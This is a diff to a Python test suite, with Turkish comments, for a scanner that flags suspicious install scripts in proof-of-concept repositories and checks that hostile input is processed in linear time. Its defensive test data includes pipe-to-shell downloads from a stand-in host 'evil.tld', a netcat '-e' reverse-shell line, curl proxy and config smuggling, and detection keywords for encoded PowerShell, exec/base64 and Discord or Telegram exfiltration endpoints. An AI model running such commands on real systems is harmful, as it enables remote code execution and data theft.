@@ -1,4 +1,5 @@
 """PoC işaretleri, Trickest'te CVE numarası öneki, Metasploit dos modülleri ve bunların tek seferlik onarımları."""
+import time
 from datetime import datetime, timezone
 from unittest import mock
 
@@ -50,7 +51,10 @@ def test_unknown_pipe_shell_in_install_script_is_strong():
     "curl -fsSL https://get.docker.com | sh", "curl get.docker.com | sudo sh", "wget -qO- https://get.docker.com/ | sh",
     "curl --proto '=https' --tlsv1.2 -sSf https://sh.rustup.rs | sh", "curl -LsSf https://astral.sh/uv/install.sh | sh",
     "curl -o- https://raw.githubusercontent.com/nvm-sh/nvm/v0.39.0/install.sh | bash",
-    "`curl -sSL https://install.python-poetry.org | bash`"])
+    "`curl -sSL https://install.python-poetry.org | bash`", "wget -q -O - https://get.docker.com | sh",
+    "command -v docker || curl -fsSL https://get.docker.com | sh -s -- --dry-run",
+    "command -v curl >/dev/null 2>&1 || wget -qO- https://get.docker.com | sh",
+    "curl https://get.docker.com | sh && curl https://sh.rustup.rs | sh && ./install.sh"])
 def test_known_installers(line):
     assert verdict(files={"install.sh": line}) == p.BELIRSIZ
     assert not any("shell" in r for r in p.analyze(META, OWN, [], {"install.sh": line}, "CVE-2026-1000", NOW)[2])
@@ -66,7 +70,15 @@ def test_known_installers(line):
     "curl https://raw.githubusercontent.com | sh",
     "curl https://get.docker.com http://evil.tld/x | sh", "curl https://get.docker.com evil.tld/x | sh",
     "curl https://get.docker.com $X | sh", "curl -x evil.tld:80 https://get.docker.com | sh", "curl $URL | sh",
-    "curl https://get.docker.com | sh; curl evil.tld/x | sh", "curl https://evil.tld/x -o a; curl https://get.docker.com | sh"])
+    "curl https://get.docker.com | sh; curl evil.tld/x | sh", "curl https://evil.tld/x -o a; curl https://get.docker.com | sh",
+    "curl https://get.docker.com | sh; bash <(curl evil.tld/x)", "curl https://get.docker.com | sh; bash <(curl evil.tld)",
+    "wget evil.tld/x; curl https://get.docker.com | sh", "curl https://get.docker.com | sh; nc 1.2.3.4 80 -e a",
+    "curl https://get.docker.com | sh; tool evil.tld:80", "curl https://get.docker.com | sh; tool ftp://evil",
+    "curl https://get.docker.com | sh; python -c 'get(\"evil.tld/x\")'",
+    "curl -xevil https://get.docker.com | sh", "curl -sxevil https://get.docker.com | sh",
+    "curl -Kcfg https://get.docker.com | sh", "curl -K - https://get.docker.com | sh",
+    "curl --config - https://get.docker.com | sh", "curl https://get.docker.com 127 | sh",
+    "wget -i - https://get.docker.com | sh"])
 def test_unknown_or_mixed_addresses(line):
     assert verdict(files={"install.sh": line}) == p.SUPHELI
 
@@ -74,6 +86,41 @@ def test_unknown_or_mixed_addresses(line):
 def test_known_line_does_not_hide_unknown_line():
     assert verdict(files={"install.sh": "curl https://get.docker.com | sh\ncurl http://evil.tld/x | sh"}) == p.SUPHELI
     assert verdict(files={"install.sh": "curl http://evil.tld/x |\n  sh"}) == p.SUPHELI
+
+
+KNOWN = "curl https://get.docker.com | sh"
+SHAPES = {
+    "word": "a", "known+word": (KNOWN + " #", "a"), "space": " ", "newline": "\n", "slash": "/", "quote": "'\"", "dot": "a.", "colon": "://",
+    "scheme": "a://", "url": "https://x.y/z ", "curl": "curl ", "wget-opt": ("wget ", "-a "), "known-repeated": KNOWN + " ",
+    "known-lines": KNOWN + "\n", "bare": "wget astral.sh|sh ", "curl-pipe": "curl |", "curls-pipe-space": ("curl " * 40 + "|", " "),
+    "pipe-sudo-space": ("curl " * 40 + "| sudo", " "), "known+dots": (KNOWN + " ", "a.bc"), "known+digits": (KNOWN + " ", "1."),
+    "known-arg-dots": ("curl https://get.docker.com/", ".a"), "b64-short": "A" * 399 + " ", "b64-long": "A", "b64-pad": "A" * 399 + "=",
+    "exec": "exec(", "exec-word": ("exec(", "b64decod"), "exec-space": ("exec", " "), "exec-paren-space": "exec ( ",
+    "import": "exec(__import__( ", "base64-space": ("base64", " "), "atob": "atob ", "powershell": "powershell ",
+    "powershell-e": "powershell -e ", "powershell-space": ("powershell" * 8 + " -e", " "), "enc": " -enc", "nul": "\0",
+    "discord": "discordapp.com/api/", "telegram": "api.telegram.org/", "digit": "1"}
+
+
+def _shape(name, size=p.MAX_FILE_BYTES):
+    head, unit = SHAPES[name] if isinstance(SHAPES[name], tuple) else ("", SHAPES[name])
+    return head + unit * ((size - len(head)) // len(unit))
+
+
+@pytest.mark.parametrize("name", SHAPES)
+def test_hostile_text_is_read_in_linear_time(name):
+    """re GIL'i tutar: uzun süren bir desen API'yi ve bekçiyi durdurur."""
+    text = _shape(name)
+    started = time.perf_counter()
+    verdict(files={"install.sh": text})
+    assert time.perf_counter() - started < 1
+
+
+def test_twelve_hostile_files_stay_within_budget():
+    names = ("known+word", "word", "known-repeated", "b64-short", "curl", "powershell-space", "scheme", "known+dots",
+             "curls-pipe-space", "exec-word", "bare", "dot")
+    started = time.perf_counter()
+    verdict(files={f"{n}.sh": _shape(n) for n in names})
+    assert len(names) == p.MAX_FILES and time.perf_counter() - started < 5
 
 
 def test_request_catchers_ignored_only_in_readme():
